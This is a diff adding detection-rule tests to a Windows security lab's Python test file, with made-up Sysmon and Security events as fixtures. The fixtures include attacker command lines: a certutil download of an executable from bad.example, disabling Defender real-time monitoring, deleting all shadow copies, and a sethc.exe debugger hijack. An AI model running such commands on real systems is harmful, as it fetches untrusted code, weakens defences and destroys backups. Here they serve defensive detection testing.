@@ -1,11 +1,15 @@
 import csv
+import json
 import os
+import re
 import tempfile
 import unittest
 
 import cef
 import evidence
+import replay
 import shift
+import sigma
 
 
 def tickets(cases, **change):
@@ -64,6 +68,66 @@ class EvidenceTest(unittest.TestCase):
             self.assertIn(t["persistence_file"][1:], listing)
             self.assertIn(t["disguised_file"][1:], listing)
 
+
+def process(image, line, parent="C:\\Windows\\explorer.exe"):
+    return {"Channel": "Sysmon", "EventID": "1", "Image": image, "CommandLine": line, "ParentImage": parent}
+
+
+SYSTEM32 = "C:\\Windows\\System32\\"
+# Rules for which the recordings under the MIT licence hold no example. These events are made up.
+MADE_UP = {
+    "admin_group_changed": {"Channel": "Security", "EventID": "4732", "TargetSid": "S-1-5-32-544"},
+    "asrep_roasting": {"Channel": "Security", "EventID": "4768", "PreAuthType": "0", "Status": "0x0"},
+    "certutil_abuse": process(SYSTEM32 + "certutil.exe", "certutil -urlcache -f http://bad.example/a a.exe"),
+    "debugger_hijack": {"Channel": "Sysmon", "EventID": "13", "Details": "cmd.exe",
+                        "TargetObject": "HKLM\\Image File Execution Options\\sethc.exe\\Debugger"},
+    "defender_weakened": process(SYSTEM32 + "powershell.exe", "Set-MpPreference -DisableRealtimeMonitoring $true"),
+    "office_shell": process(SYSTEM32 + "cmd.exe", "cmd /c x", "C:\\Office16\\WINWORD.EXE"),
+    "rundll32_script": process(SYSTEM32 + "rundll32.exe", "rundll32 javascript:x"),
+    "shadow_copies_deleted": process(SYSTEM32 + "vssadmin.exe", "vssadmin delete shadows /all /quiet"),
+}
+
+
+class RuleTest(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.rules = sigma.load()
+        cls.samples = [json.loads(line) for line in replay.SAMPLES.read_text().splitlines()]
+
+    def test_every_rule_catches_an_example(self):
+        for rule in self.rules:
+            events = [MADE_UP[rule.name]] if rule.name in MADE_UP else self.samples
+            self.assertTrue(any(rule.matches(e) for e in events), rule.name)
+
+    def test_no_rule_catches_everything(self):
+        for rule in self.rules:
+            self.assertLess(sum(rule.matches(e) for e in self.samples), len(self.samples) / 3, rule.name)
+
+    def test_compiled_wazuh_rules_are_current(self):
+        compiled = (sigma.RULES.parent / "wazuh" / "windows_rules.xml").read_text()
+        self.assertEqual(compiled, sigma.to_wazuh(self.rules), "run: docker compose run --rm lab rules")
+        ids = re.findall(r'rule id="(\d+)"', compiled)
+        self.assertEqual(len(ids), len(set(ids)))
+
+    def test_engine(self):
+        def rule(detection, condition):
+            return sigma.Rule(json.dumps({"title": "t", "level": "high", "custom": {"wazuh_id": 1}, "tags": ["attack.t1059.001"],
+                                          "logsource": {"category": "process_creation"},
+                                          "detection": {**detection, "condition": condition}}))
+        event = process("C:\\A\\Tool.exe", "tool /X one two")
+        a, b = {"Image|endswith": "\\tool.exe"}, {"CommandLine|contains|all": ["one", "two"]}
+        self.assertTrue(rule({"a": a, "b": b}, "a and b").matches(event))
+        self.assertFalse(rule({"a": a, "b": b}, "a and not b").matches(event))
+        self.assertTrue(rule({"a": a, "b": {"Missing": "x"}}, "a and not (b)").matches(event))
+        self.assertFalse(rule({"a": a}, "a").matches({**event, "EventID": "3"}))
+        self.assertFalse(rule({"a": {"Image": "tool.exe"}}, "a").matches(event))        # no modifier means the whole value
+        for bad in ({"a": {"Image|re": "x"}}, {"a": {"Image": "*x"}}):
+            with self.assertRaises(ValueError):
+                rule(bad, "a")
+        with self.assertRaises(ValueError):
+            rule({"a": a}, "a and c")
+        with self.assertRaises(ValueError):
+            rule({"a": a}, "a b")
 
 if __name__ == "__main__":
     unittest.main()
